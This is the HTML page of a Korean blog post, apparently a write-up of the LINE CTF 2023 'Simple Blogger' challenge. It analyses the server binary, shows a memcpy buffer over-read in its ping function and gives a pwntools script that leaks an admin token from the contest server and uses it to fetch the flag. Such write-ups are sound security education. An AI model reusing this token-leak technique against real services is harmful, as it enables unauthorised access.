@@ -1,0 +1,371 @@
+<!DOCTYPE html>
+<html lang=en>
+<head>
+    <!-- so meta -->
+    <meta charset="utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="HandheldFriendly" content="True">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5" />
+    <meta name="description" content="https:&#x2F;&#x2F;ctftime.org&#x2F;event&#x2F;1716   This is my Admin simple blogger. Please take a look and tell me if there are components need to be improved..&#x2F;client_nix 34.146.54.86 10007   [25 solves &#x2F; 186 po">
+<meta property="og:type" content="article">
+<meta property="og:title" content="LINE CTF 2023 - Simple Blogger (memcpy)">
+<meta property="og:url" content="https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/index.html">
+<meta property="og:site_name" content="jir4vv1t">
+<meta property="og:description" content="https:&#x2F;&#x2F;ctftime.org&#x2F;event&#x2F;1716   This is my Admin simple blogger. Please take a look and tell me if there are components need to be improved..&#x2F;client_nix 34.146.54.86 10007   [25 solves &#x2F; 186 po">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/main.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/sub_4014D2.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/parsing_header.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/get_flag.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/ping.png">
+<meta property="og:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/flag.png">
+<meta property="article:published_time" content="2023-04-04T22:00:00.000Z">
+<meta property="article:modified_time" content="2026-01-06T19:22:55.373Z">
+<meta property="article:author" content="jir4vv1t">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://jir4vv1t.github.io/images/230405-linectf2023-simple_blogger/main.png">
+    
+    
+      
+        
+          <link rel="shortcut icon" href="/images/judy.jpg">
+        
+      
+      
+        
+          <link rel="icon" type="image/png" href="/images/judy.jpg" sizes="192x192">
+        
+      
+      
+        
+          <link rel="apple-touch-icon" sizes="180x180" href="/images/judy.jpg">
+        
+      
+    
+    <!-- title -->
+    <title>LINE CTF 2023 - Simple Blogger (memcpy)</title>
+    <!-- async scripts -->
+    <!-- Google Analytics -->
+
+
+    <!-- Umami Analytics -->
+
+
+    <!-- styles -->
+    
+<link rel="stylesheet" href="/css/style.css">
+
+    <!-- persian styles -->
+    
+    <!-- rss -->
+    
+    
+	<!-- mathjax -->
+	
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+<body class="max-width mx-auto px3 ltr">
+    
+      <div id="header-post">
+  <a id="menu-icon" href="#" aria-label="Menu"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="menu-icon-tablet" href="#" aria-label="Menu"><i class="fa-solid fa-bars fa-lg"></i></a>
+  <a id="top-icon-tablet" href="#" aria-label="Top" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');" style="display:none;"><i class="fa-solid fa-chevron-up fa-lg"></i></a>
+  <span id="menu">
+    <span id="nav">
+      <ul>
+        <!--
+       --><li><a href="/">Home</a></li><!--
+     --><!--
+       --><li><a href="/archives/">Writing</a></li><!--
+     -->
+      </ul>
+    </span>
+    <br/>
+    <span id="actions">
+      <ul>
+        
+        <li><a class="icon" aria-label="Previous post" href="/2023/06/01/230601-defcon2023-test-your-luck/"><i class="fa-solid fa-chevron-left" aria-hidden="true" onmouseover="$('#i-prev').toggle();" onmouseout="$('#i-prev').toggle();"></i></a></li>
+        
+        
+        <li><a class="icon" aria-label="Next post" href="/2023/03/18/230318-kalmarctf2023-mjs/"><i class="fa-solid fa-chevron-right" aria-hidden="true" onmouseover="$('#i-next').toggle();" onmouseout="$('#i-next').toggle();"></i></a></li>
+        
+        <li><a class="icon" aria-label="Back to top" href="#" onclick="$('html, body').animate({ scrollTop: 0 }, 'fast');"><i class="fa-solid fa-chevron-up" aria-hidden="true" onmouseover="$('#i-top').toggle();" onmouseout="$('#i-top').toggle();"></i></a></li>
+        <li><a class="icon" aria-label="Share post" href="#"><i class="fa-solid fa-share-alt" aria-hidden="true" onmouseover="$('#i-share').toggle();" onmouseout="$('#i-share').toggle();" onclick="$('#share').toggle();return false;"></i></a></li>
+      </ul>
+      <span id="i-prev" class="info" style="display:none;">Previous post</span>
+      <span id="i-next" class="info" style="display:none;">Next post</span>
+      <span id="i-top" class="info" style="display:none;">Back to top</span>
+      <span id="i-share" class="info" style="display:none;">Share post</span>
+    </span>
+    <br/>
+    <div id="share" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/"><i class="fab fa-facebook " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&text=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-twitter " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-linkedin " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://pinterest.com/pin/create/bookmarklet/?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&is_video=false&description=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-pinterest " aria-hidden="true"></i></a></li>
+  <li><a class="icon" href="mailto:?subject=LINE CTF 2023 - Simple Blogger (memcpy)&body=Check out this article: https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/"><i class="fa-solid fa-envelope " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://getpocket.com/save?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-get-pocket " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://reddit.com/submit?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-reddit " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.stumbleupon.com/submit?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-stumbleupon " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://digg.com/submit?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-digg " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.tumblr.com/share/link?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&name=LINE CTF 2023 - Simple Blogger (memcpy)&description="><i class="fab fa-tumblr " aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://news.ycombinator.com/submitlink?u=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&t=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-hacker-news " aria-hidden="true"></i></a></li>
+</ul>
+
+    </div>
+    
+    
+      <div id="toc">
+        <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Analysis"><span class="toc-number">1.</span> <span class="toc-text">Analysis</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Solve"><span class="toc-number">2.</span> <span class="toc-text">Solve</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit-Code"><span class="toc-number">2.1.</span> <span class="toc-text">Exploit Code</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#tmi"><span class="toc-number">3.</span> <span class="toc-text">tmi</span></a></li></ol>
+      </div>
+    
+  </span>
+</div>
+
+    
+    <div class="content index py4 ">
+        
+        <article class="post h-entry" itemscope itemtype="http://schema.org/BlogPosting">
+  <header>
+    
+    <h1 class="posttitle p-name" itemprop="name headline">
+        LINE CTF 2023 - Simple Blogger (memcpy)
+    </h1>
+
+
+
+    <div class="meta">
+      <span class="author p-author h-card" itemprop="author" itemscope itemtype="http://schema.org/Person">
+        <span class="p-name" itemprop="name">jir4vv1t</span>
+      </span>
+      
+    <div class="postdate">
+      
+        <time datetime="2023-04-04T22:00:00.000Z" class="dt-published" itemprop="datePublished">2023-04-05</time>
+        
+      
+    </div>
+
+
+      
+    <div class="article-category">
+        <i class="fa-solid fa-archive"></i>
+        <a class="category-link" href="/categories/WriteUp/">WriteUp</a> › <a class="category-link" href="/categories/WriteUp/LINE/">LINE</a>
+    </div>
+
+
+      
+
+    </div>
+  </header>
+  
+
+  <div class="content e-content" itemprop="articleBody">
+    <ul>
+<li><a target="_blank" rel="noopener" href="https://ctftime.org/event/1716">https://ctftime.org/event/1716</a></li>
+</ul>
+<blockquote>
+<p>This is my Admin simple blogger. Please take a look and tell me if there are components need to be improved.<br><code>./client_nix 34.146.54.86 10007</code></p>
+</blockquote>
+<ul>
+<li>[25 solves &#x2F; 186 points]</li>
+</ul>
+<p>약속 있어서 대회 때는 참여 못하고 대회 끝나고 풀이해보았다. 정말 열심히 분석한 것에 비해 플래그는 생각보다 쉽게 얻을 수 있었다.</p>
+<h2 id="Analysis"><a href="#Analysis" class="headerlink" title="Analysis"></a>Analysis</h2><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line">.</span><br><span class="line">|</span><br><span class="line">├── agent</span><br><span class="line">│   ├── admin_janitor.py</span><br><span class="line">│   ├── cron</span><br><span class="line">│   ├── Dockerfile</span><br><span class="line">│   └── entrypoint.sh</span><br><span class="line">├── client</span><br><span class="line">│   └── client_nix</span><br><span class="line">├── docker-compose.yml</span><br><span class="line">├── init.sql</span><br><span class="line">├── server</span><br><span class="line">│   ├── Dockerfile</span><br><span class="line">│   ├── flag</span><br><span class="line">│   ├── nsjail</span><br><span class="line">│   ├── nsjail.cfg</span><br><span class="line">│   ├── server_nix</span><br><span class="line">│   └── simple_blogger.db</span><br><span class="line">├── simple_blogger.db</span><br><span class="line">├── start_server.sh</span><br><span class="line">└── stop_server.sh</span><br></pre></td></tr></table></figure>
+
+<p>일단 문제에서 주어진 파일들을 살펴보자. 서버와 클라이언트가 존재한다. flag는 서버 측에 있는 것으로 보아.. 서버의 취약점을 이용해서 flag를 읽어오거나 쉘을 획득하는 문제일 것이라 생각했다. agent 폴더를 조금 더 빨리 봤으면 코드를 조금 더 빨리 작성할 수 있었을 텐데.. &#x3D;ㅅ&#x3D;</p>
+<p><code>server_nix</code> 을 분석해보자. 먼저 <code>main</code> 이다.</p>
+<img src="/images/230405-linectf2023-simple_blogger/main.png" width=700/>
+<br>
+
+<p>먼저 read 함수로 buf에 입력을 받고 <code>sub_4014D2</code> 함수에 input 변수와 함께 인자로 들어간다. 저 함수의 역할은 입력받은 buf 변수에서 input 변수로 내용을 복사한다. 그리고 switch 문으로 6가지의 기능을 실행시킬 수 있는데 <code>get_flag</code> 함수가 눈에 띈다. 최종적으로 저 함수를 실행시켜야할 것 같은데 입력값을 어떻게 주면 좋을지 <code>sub_4014D2</code> 함수를 분석했다.</p>
+<img src="/images/230405-linectf2023-simple_blogger/sub_4014D2.png" width=600/>
+<br>
+
+<p>memcpy 등으로 input 변수에다 여러 데이터들을 복사하는 것을 알 수 있고, 구조체의 구조는 <code>parsing_header</code> 함수를 먼저 분석해서 알 수 있었다.</p>
+<img src="/images/230405-linectf2023-simple_blogger/parsing_header.png" width=500/>
+<br>
+
+<p>위 함수에서 version, operation, length 오프셋을 알 수 있고 <code>sub_4014D2</code> 함수에서 토큰을 복사하는 과정에서 2번째 오프셋부터 16바이트가 토큰 값이라는 것을 알 수 있었다. 그리고 코드를 더 분석하다보니 length 뒤에는 데이터의 길이가 온다. 아참, length 길이 제한이 있는 것도 기억하자.</p>
+<p>참고로 <code>((*(buf + 18) &lt;&lt; 8) | *(buf + 19))</code>은 빅엔디안으로 수를 표현한 것이다.</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">msg = p64(<span class="number">0x4142434445464748</span>)</span><br><span class="line"></span><br><span class="line">payload = p8(<span class="number">1</span>) <span class="comment"># version  # 0</span></span><br><span class="line">payload += p8(<span class="number">4</span>) <span class="comment"># operation 1~6 # 1</span></span><br><span class="line">payload += p64(<span class="number">0</span>) + p64(<span class="number">0</span>) <span class="comment"># 16바이트 token # 2</span></span><br><span class="line">payload += p16(<span class="built_in">len</span>(msg), endian=<span class="string">&#x27;big&#x27;</span>) <span class="comment"># 18</span></span><br><span class="line">payload += msg</span><br></pre></td></tr></table></figure>
+
+<p>이런식으로 operation과 msg 값을 바꿔주면서 내가 원하는 기능을 실행시킬 수 있다. 분석하면서 내가 정리한 구조체는 아래와 같다. 참고로 구조체는 한 번에 정리할 수 있는 것이 아니라 다른 함수들도 보면서 정리할 수 있다.</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="class"><span class="keyword">struct</span> <span class="title">InputMessage</span></span></span><br><span class="line"><span class="class">&#123;</span></span><br><span class="line">  <span class="type">uint8_t</span> version;</span><br><span class="line">  <span class="type">uint8_t</span> operation;</span><br><span class="line">  <span class="type">uint8_t</span> token[<span class="number">16</span>];</span><br><span class="line">  <span class="type">uint8_t</span> size[<span class="number">2</span>];</span><br><span class="line">  <span class="type">uint64_t</span> data_size;</span><br><span class="line">  <span class="type">uint8_t</span> data[<span class="number">1024</span>];</span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
+
+<p>이제 <code>get_flag</code> 함수를 보고 flag를 실행시켜야할 조건 같은 것이 있는지 살펴보자.</p>
+<img src="/images/230405-linectf2023-simple_blogger/get_flag.png" width=700/>
+<br>
+
+<p><code>check_auth(token_input)</code>이 1이면 flag를 출력해주는데 이는 priv가 1인 경우, 즉 admin인 경우를 의미한다. 참고로 해당 함수에서 priv를 가져오는 것은 database에서 쿼리를 날려서 가져오는데 아래와 같이 생겼다.</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> priv <span class="keyword">FROM</span> sess <span class="keyword">WHERE</span> token <span class="operator">=</span> ?</span><br></pre></td></tr></table></figure>
+
+<p>한편, admin의 priv가 1이다? 이것은 어디서 세팅될까. <code>login</code> 기능에서 <code>super_admin</code>이면 priv가 0, <code>admin</code>이면 priv가 1, 일반 계정이면 priv를 2로 세팅해주는 함수가 존재한다. 또한 토큰 값을 생성해주고 출력까지 해준다. 만약 <code>admin</code>으로 로그인에 성공하면 자연스럽게 토큰 값을 릭해서 <code>get_flag</code> 함수를 실행시키면 되지 않을까? 라고 생각했다.</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">INSERT INTO</span> sess(token, priv) <span class="keyword">VALUES</span>(?, ?)</span><br></pre></td></tr></table></figure>
+
+<p>이쯤되어서 문제에서 제공된 <code>init.sql</code>을 살펴보자.</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE TABLE</span> blog(id <span class="type">INTEGER</span> <span class="keyword">PRIMARY KEY</span> AUTOINCREMENT, name <span class="type">VARCHAR</span>(<span class="number">20</span>), message <span class="type">VARCHAR</span>(<span class="number">500</span>));</span><br><span class="line"><span class="keyword">INSERT INTO</span> blog(name, message) <span class="keyword">VALUES</span>(<span class="string">&#x27;Super Admin&#x27;</span>, <span class="string">&#x27;&lt;script&gt;alert(&quot;XSS&quot;)&lt;/script&gt;&#x27;</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">CREATE TABLE</span> account(id <span class="type">INTEGER</span> <span class="keyword">PRIMARY KEY</span> AUTOINCREMENT, name <span class="type">VARCHAR</span>(<span class="number">20</span>), <span class="keyword">user</span> <span class="type">VARCHAR</span>(<span class="number">20</span>), pass <span class="type">VARCHAR</span>(<span class="number">20</span>));</span><br><span class="line"><span class="keyword">INSERT INTO</span> account(name, <span class="keyword">user</span>, pass) <span class="keyword">VALUES</span>(<span class="string">&#x27;super_admin&#x27;</span>, <span class="string">&#x27;super_admin&#x27;</span>, HEX(RANDOMBLOB(<span class="number">16</span>)));</span><br><span class="line"><span class="keyword">INSERT INTO</span> account(name, <span class="keyword">user</span>, pass) <span class="keyword">VALUES</span>(<span class="string">&#x27;admin&#x27;</span>, <span class="string">&#x27;admin&#x27;</span>, HEX(RANDOMBLOB(<span class="number">16</span>)));</span><br><span class="line"><span class="keyword">INSERT INTO</span> account(name, <span class="keyword">user</span>, pass) <span class="keyword">VALUES</span>(<span class="string">&#x27;guest&#x27;</span>, <span class="string">&#x27;guest&#x27;</span>, <span class="string">&#x27;guest&#x27;</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">CREATE TABLE</span> sess(token <span class="type">BLOB</span>, priv <span class="type">INT</span>);</span><br><span class="line"><span class="keyword">INSERT INTO</span> sess(token, priv) <span class="keyword">VALUES</span>(RANDOMBLOB(<span class="number">16</span>), <span class="number">1</span>);</span><br></pre></td></tr></table></figure>
+
+<p>아쉽게도 우리는 guest밖에 로그인을 하지 못한다. <code>HEX(RANDOMBLOB(16)</code>은 init.sql이 실행될 때 랜덤한 값으로 전부 다 다르게 들어간다. 그래서 앞에서 한 가설은 사용하지 못했다. guest밖에 로그인을 하지 못한다는 사실을 인지하고 <code>read_msg</code>와 <code>write_msg</code> 기능을 살펴봤는데 본격적인 구현에 앞서 토큰 값과 priv를 확인한다. 즉, 해당 기능을 이용할 수 있는지 권한을 확인하고 있었다. admin이어야 두 기능을 이용할 수 있다.. 그래서 두 기능은 볼 필요가 없었다.</p>
+<p>자 마지막으로 <code>ping</code> 기능..만 남았다.</p>
+<img src="/images/230405-linectf2023-simple_blogger/ping.png" width=700/>
+<br>
+
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> token <span class="keyword">FROM</span> sess <span class="keyword">WHERE</span> rowid <span class="operator">=</span><span class="operator">=</span> <span class="number">1</span></span><br></pre></td></tr></table></figure>
+
+<p>위 쿼리로 token을 하나 읽어와서 지역 변수에 저장한다. 그리고 취약점은 바로 아래에서 발생한다.</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">*(ptr + <span class="number">1</span>) = size;</span><br><span class="line"><span class="built_in">memcpy</span>(ptr + <span class="number">0x10</span>, dest, *(ptr + <span class="number">1</span>)); <span class="comment">// bof</span></span><br><span class="line">print_argu(ptr);</span><br></pre></td></tr></table></figure>
+
+<p>size 값은 우리의 input이기 때문에 overflow가 발생할 가능성이 있다. overflow가 발생하면 <code>dest</code> 뒤에 있는 것도 출력할 수 있다. 마침 <code>dest</code> 뒤에 있는 건 아래와 같이 <code>admin_token</code>이다! 바로 익스 코드를 작성하러 가자.</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> dest[<span class="number">4</span>]; <span class="comment">// [rsp+20h] [rbp-40h] BYREF</span></span><br><span class="line">__int64 admin_token; <span class="comment">// [rsp+24h] [rbp-3Ch] BYREF</span></span><br></pre></td></tr></table></figure>
+
+<h2 id="Solve"><a href="#Solve" class="headerlink" title="Solve"></a>Solve</h2><ol>
+<li><code>ping</code> 기능을 이용해 <code>admin_token</code> leak</li>
+<li><code>admin_token</code>을 가지고 <code>get_flag</code> 실행!</li>
+</ol>
+<h3 id="Exploit-Code"><a href="#Exploit-Code" class="headerlink" title="Exploit Code"></a>Exploit Code</h3><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"><span class="keyword">import</span> struct, os, binascii, time</span><br><span class="line"></span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span></span><br><span class="line">context.log_level = <span class="string">&#x27;DEBUG&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># p = process(&#x27;./server/server_nix&#x27;)</span></span><br><span class="line">p = remote(<span class="string">&#x27;34.146.54.86&#x27;</span>, <span class="number">10007</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 1. ping</span></span><br><span class="line">msg = <span class="string">b&#x27;PING&#x27;</span></span><br><span class="line"></span><br><span class="line">payload = p8(<span class="number">1</span>) <span class="comment"># version  # 0</span></span><br><span class="line">payload += p8(<span class="number">1</span>) <span class="comment"># operation 1~6 # 1</span></span><br><span class="line">payload += p64(<span class="number">0</span>) + p64(<span class="number">0</span>) <span class="comment"># 16바이트 token# 2</span></span><br><span class="line">payload += p16(<span class="number">0x400</span>, endian=<span class="string">&#x27;big&#x27;</span>) <span class="comment"># 18</span></span><br><span class="line"><span class="comment"># payload += p8(0) # 18</span></span><br><span class="line"><span class="comment"># payload += p8(len(msg)+200) # 19 -&gt; length = 8</span></span><br><span class="line">payload += msg</span><br><span class="line"></span><br><span class="line"><span class="comment"># pause()</span></span><br><span class="line">p.send(payload) </span><br><span class="line"></span><br><span class="line">p.recvuntil(<span class="string">&#x27;PONG&#x27;</span>)</span><br><span class="line">token = p.recv(<span class="number">16</span>)</span><br><span class="line">info(<span class="built_in">repr</span>(token))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 2. get flag</span></span><br><span class="line"></span><br><span class="line">msg = <span class="string">b&#x27;a&#x27;</span></span><br><span class="line"></span><br><span class="line">payload = p8(<span class="number">1</span>) <span class="comment"># version  # 0</span></span><br><span class="line">payload += p8(<span class="number">6</span>) <span class="comment"># operation 1~6 # 1</span></span><br><span class="line">payload += token <span class="comment"># 16바이트 token# 2</span></span><br><span class="line">payload += p16(<span class="built_in">len</span>(msg), endian=<span class="string">&#x27;big&#x27;</span>) <span class="comment"># 18</span></span><br><span class="line">payload += msg</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line">p.send(payload) </span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+
+<img src="/images/230405-linectf2023-simple_blogger/flag.png" width=500/>
+<br>
+
+<h2 id="tmi"><a href="#tmi" class="headerlink" title="tmi"></a>tmi</h2><p>처음에 agent 폴더를 확인했으면 문제 풀이가 더 빨랐을 것이라 판단된다. agent 폴더에서는 cron을 이용해서 매분마다 admin으로 로그인해서 database 내용을 지우는 역할을 한다. 참고로 이 기능은 <code>ping</code> 함수에 있다. 아무튼 저런 역할을 하는데, 저걸 수행하기 위해 파이썬 스크립트가 하나 들어있었다. </p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">def</span> <span class="title function_">auth</span>():</span><br><span class="line">    payload = <span class="string">b&#x27;\x01\x02&#x27;</span></span><br><span class="line">    payload += <span class="string">b&#x27;\x41&#x27;</span>*<span class="number">16</span></span><br><span class="line">    cred = <span class="string">&#x27;&#123;0&#125;:&#123;1&#125;&#x27;</span>.<span class="built_in">format</span>(ADMIN_USER, ADMIN_PASS)</span><br><span class="line">    cred_len = <span class="built_in">len</span>(cred)</span><br><span class="line">    payload += struct.pack(<span class="string">&#x27;&gt;H&#x27;</span>, cred_len)</span><br><span class="line">    payload += cred.encode(<span class="string">&#x27;utf-8&#x27;</span>)</span><br><span class="line">    <span class="built_in">print</span>(payload)</span><br><span class="line">    <span class="keyword">return</span> payload</span><br></pre></td></tr></table></figure>
+
+<p>일부분만 가져왔는데, 이걸 빨리 봤으면 구조체를 더 쉽고 빠르게 분석해서 서버의 기능을 조금 더 빨리 트리거할 수 있지 않았을까 라는 생각이 든다. 하지만 덕분에 분석에 대한 자신감을 얻었으니.. 나쁜건 없다고 생각된다.</p>
+<p>그리고 이 cron으로 처음에 익스 방향을 헷갈렸는데, 저 파이썬 스크립트를 실행하면 메모리에 admin의 password가 남아서 <code>ping</code> 함수를 통해 leak할 수 있었다. (물론 로컬에서만.. 도커도 아니고..) 로컬에서만 가능했던 이유는 .. 저 파이썬 스크립트를 익스 코드에 포함시켜 cron하는 것처럼 해줬다. 이렇게 하면 큰일난다. ㅎ 애초에 말도 안되는 생각이니 이해하려고 하지 말자.</p>
+<p>아 그리고 일주일 전에 대회 서버로 문제를 풀 때 guest로도 로그인이 안되는 이슈가 있었다. 대회 중에는 문제 푸는데 지장이 없다고 공지하였다고 한다. 대회 때 풀이하려고 했으면.. <code>ping</code> 함수만 열심히 봤겠지..? 아무튼 이번 기회를 통해 ctf 기간에 열심히 참여해야할 이유를 느꼈다. 기간 내에 풀었으면 더 기분 좋았을 것 같다. 사실 끝나고 풀어도 기분좋긴 하다.</p>
+<p>이 문제를 풀고 그 다음 문제도 열어봤는데 사실 아직까지 익스 코드를 스스로 작성하지 못하였다. 요즘 다른거에 빠져서.. </p>
+
+  </div>
+</article>
+
+
+
+        
+          <div id="footer-post-container">
+  <div id="footer-post">
+
+    <div id="nav-footer" style="display: none">
+      <ul>
+        
+          <li><a href="/">Home</a></li>
+        
+          <li><a href="/archives/">Writing</a></li>
+        
+      </ul>
+    </div>
+
+    
+    
+      <div id="toc-footer" style="display: none">
+        <ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#Analysis"><span class="toc-number">1.</span> <span class="toc-text">Analysis</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Solve"><span class="toc-number">2.</span> <span class="toc-text">Solve</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#Exploit-Code"><span class="toc-number">2.1.</span> <span class="toc-text">Exploit Code</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#tmi"><span class="toc-number">3.</span> <span class="toc-text">tmi</span></a></li></ol>
+      </div>
+    
+
+    <div id="share-footer" style="display: none">
+      <ul>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.facebook.com/sharer.php?u=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/"><i class="fab fa-facebook fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="https://twitter.com/share?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&text=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-twitter fa-lg" aria-hidden="true"></i></a></li>
+  <li><a class="icon" target="_blank" rel="noopener" href="http://www.linkedin.com/shareArticle?url=https://jir4vv1t.github.io/2023/04/05/230405-linectf2023-simple_blogger/&title=LINE CTF 2023 - Simple Blogger (memcpy)"><i class="fab fa-linkedin fa-lg" aria-hidden="true"></i></a></li>
